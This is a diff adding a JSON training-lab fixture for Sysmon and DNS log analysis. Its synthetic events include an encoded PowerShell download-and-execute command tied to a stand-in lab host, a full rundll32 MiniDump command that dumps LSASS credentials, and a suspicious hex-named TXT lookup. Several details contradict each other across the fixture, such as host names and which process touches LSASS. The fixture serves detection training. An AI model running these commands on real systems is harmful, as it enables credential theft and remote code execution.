@@ -1,0 +1,250 @@
+{
+  "defensive_takeaway": "Block Office child processes with ASR, enable Script Block Logging, and monitor LSASS opens with non-system callers. Process trees can be spoofed, so corroborate with network and image-load evidence.",
+  "endpoints": {
+    "/datasets/sysmon.jsonl": [
+      {
+        "marker": "WINWORD.EXE",
+        "note": "synthetic case marker"
+      },
+      {
+        "@timestamp": "2026-11-16T09:02:10Z",
+        "event": {
+          "action": "process_start",
+          "category": [
+            "process"
+          ],
+          "code": "1"
+        },
+        "file": {
+          "hash": {
+            "sha256": "1111111111111111111111111111111111111111111111111111111111111111"
+          }
+        },
+        "process": {
+          "command_line": "powershell.exe -NoP -NonI -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+          "name": "powershell.exe",
+          "parent": {
+            "command_line": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+            "name": "WINWORD.EXE"
+          }
+        },
+        "user": {
+          "domain": "LAB",
+          "name": "analyst"
+        },
+        "winlog": {
+          "channel": "Microsoft-Windows-Sysmon/Operational",
+          "computer": "WS-01",
+          "event_id": 1
+        }
+      },
+      {
+        "@timestamp": "2026-11-16T09:02:12Z",
+        "destination": {
+          "hostname": "updates.lab.example",
+          "ip": "10.20.0.53",
+          "port": 53
+        },
+        "event": {
+          "action": "network_connect",
+          "category": [
+            "network"
+          ],
+          "code": "3"
+        },
+        "process": {
+          "name": "powershell.exe"
+        },
+        "source": {
+          "ip": "10.20.0.15",
+          "port": 51022
+        },
+        "user": {
+          "domain": "LAB",
+          "name": "analyst"
+        },
+        "winlog": {
+          "channel": "Microsoft-Windows-Sysmon/Operational",
+          "computer": "WS-01",
+          "event_id": 3
+        }
+      },
+      {
+        "@timestamp": "2026-11-16T09:02:16Z",
+        "event": {
+          "action": "file_create",
+          "category": [
+            "file"
+          ],
+          "code": "11"
+        },
+        "file": {
+          "hash": {
+            "sha256": "2222222222222222222222222222222222222222222222222222222222222222"
+          },
+          "path": "C:\\Users\\analyst\\AppData\\Roaming\\svc_shadow.dll"
+        },
+        "process": {
+          "name": "powershell.exe"
+        },
+        "user": {
+          "domain": "LAB",
+          "name": "analyst"
+        },
+        "winlog": {
+          "channel": "Microsoft-Windows-Sysmon/Operational",
+          "computer": "WS-01",
+          "event_id": 11
+        }
+      },
+      {
+        "@timestamp": "2026-11-16T09:03:05Z",
+        "event": {
+          "action": "process_access",
+          "category": [
+            "process"
+          ],
+          "code": "10"
+        },
+        "process": {
+          "command_line": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\Windows\\Temp\\lsass.dmp full",
+          "name": "rundll32.exe"
+        },
+        "target": {
+          "process": {
+            "id": 624,
+            "name": "lsass.exe"
+          }
+        },
+        "user": {
+          "domain": "LAB",
+          "name": "svc_shadow"
+        },
+        "winlog": {
+          "channel": "Microsoft-Windows-Sysmon/Operational",
+          "computer": "DC-01",
+          "event_id": 10
+        }
+      }
+    ],
+    "/datasets/zeek-dns.jsonl": [
+      {
+        "marker": "WINWORD.EXE",
+        "note": "synthetic case marker"
+      },
+      {
+        "TTLs": [
+          300
+        ],
+        "answers": [
+          "10.20.0.80"
+        ],
+        "id.orig_h": "10.20.0.15",
+        "id.orig_p": 51000,
+        "id.resp_h": "10.20.0.53",
+        "id.resp_p": 53,
+        "proto": "udp",
+        "qclass": 1,
+        "qclass_name": "C_INTERNET",
+        "qtype": 1,
+        "qtype_name": "A",
+        "query": "www.lab.example",
+        "rcode": 0,
+        "rcode_name": "NOERROR",
+        "trans_id": 101,
+        "ts": "2026-11-16T09:01:00.000000Z",
+        "uid": "D1"
+      },
+      {
+        "TTLs": [
+          60
+        ],
+        "answers": [
+          "10.20.0.53"
+        ],
+        "id.orig_h": "10.20.0.15",
+        "id.orig_p": 51001,
+        "id.resp_h": "10.20.0.53",
+        "id.resp_p": 53,
+        "proto": "udp",
+        "qclass": 1,
+        "qclass_name": "C_INTERNET",
+        "qtype": 1,
+        "qtype_name": "A",
+        "query": "time.lab.example",
+        "rcode": 0,
+        "rcode_name": "NOERROR",
+        "trans_id": 102,
+        "ts": "2026-11-16T09:01:02.000000Z",
+        "uid": "D2"
+      },
+      {
+        "TTLs": [
+          30
+        ],
+        "answers": [
+          "v=spf1 -all"
+        ],
+        "id.orig_h": "10.20.0.15",
+        "id.orig_p": 51022,
+        "id.resp_h": "10.20.0.53",
+        "id.resp_p": 53,
+        "proto": "udp",
+        "qclass": 1,
+        "qclass_name": "C_INTERNET",
+        "qtype": 16,
+        "qtype_name": "TXT",
+        "query": "c2f4a91b7d3e5f6081a2b3c4d5e6f708192a3b4c5d6e7f8091a2b3c4d5e6f708.lab.example",
+        "rcode": 0,
+        "rcode_name": "NOERROR",
+        "trans_id": 103,
+        "ts": "2026-11-16T09:02:12.000000Z",
+        "uid": "D3"
+      },
+      {
+        "TTLs": [
+          300
+        ],
+        "answers": [
+          "10.20.0.53"
+        ],
+        "id.orig_h": "10.20.0.15",
+        "id.orig_p": 51024,
+        "id.resp_h": "10.20.0.53",
+        "id.resp_p": 53,
+        "proto": "udp",
+        "qclass": 1,
+        "qclass_name": "C_INTERNET",
+        "qtype": 1,
+        "qtype_name": "A",
+        "query": "updates.lab.example",
+        "rcode": 0,
+        "rcode_name": "NOERROR",
+        "trans_id": 104,
+        "ts": "2026-11-16T09:02:18.000000Z",
+        "uid": "D4"
+      }
+    ]
+  },
+  "environment": "`sensor:8080` serves `/datasets/sysmon.jsonl` and `/datasets/zeek-dns.jsonl`.",
+  "lab_id": "detection-1-2-sysmon-process-tree",
+  "objective": "Reconstruct an Office-to-PowerShell process tree from Sysmon Event ID 1, correlate Event ID 3 with DNS/TLS flow names, and identify Event ID 10 LSASS access.",
+  "proof": "WINWORD.EXE",
+  "records": [
+    {
+      "confidence": "provisional",
+      "id": "ev-01",
+      "marker": "WINWORD.EXE",
+      "observation": "`WINWORD.EXE` spawns `powershell.exe -enc ...` fetching `sync-update.lab.example/agent.ps1`, then a connection to the same resolved address and an LSASS access event from the same PowerShell PID.",
+      "source": "synthetic-case-fixture"
+    }
+  ],
+  "report_questions": [
+    "which parent-child edge is the strongest indicator?",
+    "what benign explanation exists for an Office child process?",
+    "which ASR rule would block it?"
+  ],
+  "scenario": "An analyst suspects a malicious document opened on `fin-laptop07.lab.example`. Sysmon events are available for the same window. Reconstruct the process tree, find the outbound connection, and identify the credential-access attempt.",
+  "tasks": "1. Build parent-child links from Event ID 1; find the `WINWORD.EXE` child chain.\n2. Decode the base64 PowerShell command line enough to name the downloaded file.\n3. Match Event ID 3 destination IP to a DNS answer in `zeek-dns.jsonl`.\n4. Identify Event ID 10 with `TargetImage` ending `lsass.exe` and state why it is credential access.",
+  "title": "Sysmon Process and Network Telemetry"
+}
